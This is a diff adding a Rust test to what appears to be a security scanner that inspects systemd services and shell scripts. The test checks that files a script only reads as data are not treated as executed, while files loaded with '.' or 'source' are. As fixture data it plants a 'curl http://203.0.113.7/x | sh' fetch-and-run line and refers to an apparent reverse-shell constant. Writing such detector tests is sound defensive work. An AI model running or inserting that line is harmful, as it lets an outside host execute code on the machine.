@@ -195,3 +195,64 @@ fn an_ordinary_backup_script_stays_low() {
     assert!(!about.is_empty(), "the cron job is still reported");
     assert!(about.iter().all(|f| f.severity <= Severity::Low), "{:?}", shown(&report));
 }
+
+/// A file that a script only opens or reads as data is not followed: a line in it runs nothing.
+/// What is run or read in with `.` or `source` is.
+#[test]
+fn a_data_file_that_a_script_opens_is_not_followed() {
+    let bad = "curl http://203.0.113.7/x | sh";
+    let script = "#!/bin/sh\n\
+        complete() {\n\
+        python3 -I - <<'PY'\n\
+        import json, sys\n\
+        summary = json.load(open(\"/opt/a/data.json\"))\n\
+        print(open('/opt/a/data2'))\n\
+        PY\n\
+        }\n\
+        while read -r line; do echo \"$line\"; done < /opt/a/data3\n\
+        x=$(cat /opt/a/data4)\n\
+        grep -q ok /opt/a/data5 && echo fine\n\
+        cat <<EOF >/tmp/out\n\
+        /opt/a/data6\n\
+        EOF\n\
+        complete\n";
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/systemd/system/a.service", "[Service]\nExecStart=/opt/a/run.sh\n", 0o644);
+    write(root, "/opt/a/run.sh", script, 0o755);
+    let data = ["/opt/a/data.json", "/opt/a/data2", "/opt/a/data3", "/opt/a/data4", "/opt/a/data5", "/opt/a/data6"];
+    for file in data {
+        write(root, file, &format!("{bad}\n"), 0o755);
+    }
+    let report = scan(root);
+    let subjects = |report: &Report| -> Vec<String> {
+        let mut all: Vec<String> = report.findings.iter().flat_map(|f| f.subjects.clone()).collect();
+        all.sort();
+        all
+    };
+    for f in &report.findings {
+        assert!(!f.evidence.contains(bad), "the data's line is no line that runs: {:?}", shown(&report));
+        assert!(
+            !f.subjects.iter().any(|s| data.iter().any(|d| s.starts_with(&format!("{d} content ")))),
+            "{:?}",
+            f.subjects
+        );
+    }
+    // the data changes: what an approved finding is about stays the same
+    let before = subjects(&report);
+    for file in data {
+        write(root, file, &format!("{bad}\n# changed\n"), 0o755);
+    }
+    assert_eq!(subjects(&scan(root)), before);
+    // what is read in with `.` or `source` is followed
+    for line in [". /opt/a/conf", "source /opt/a/conf"] {
+        write(root, "/opt/a/run.sh", &format!("#!/bin/sh\n{line}\n"), 0o755);
+        write(root, "/opt/a/conf", &format!("{REVERSE}\n"), 0o644);
+        let report = scan(root);
+        assert!(
+            carried(&report, "/opt/a/conf", REVERSE).is_some_and(|(s, _)| s >= Severity::High),
+            "{line}: {:?}",
+            shown(&report)
+        );
+    }
+}
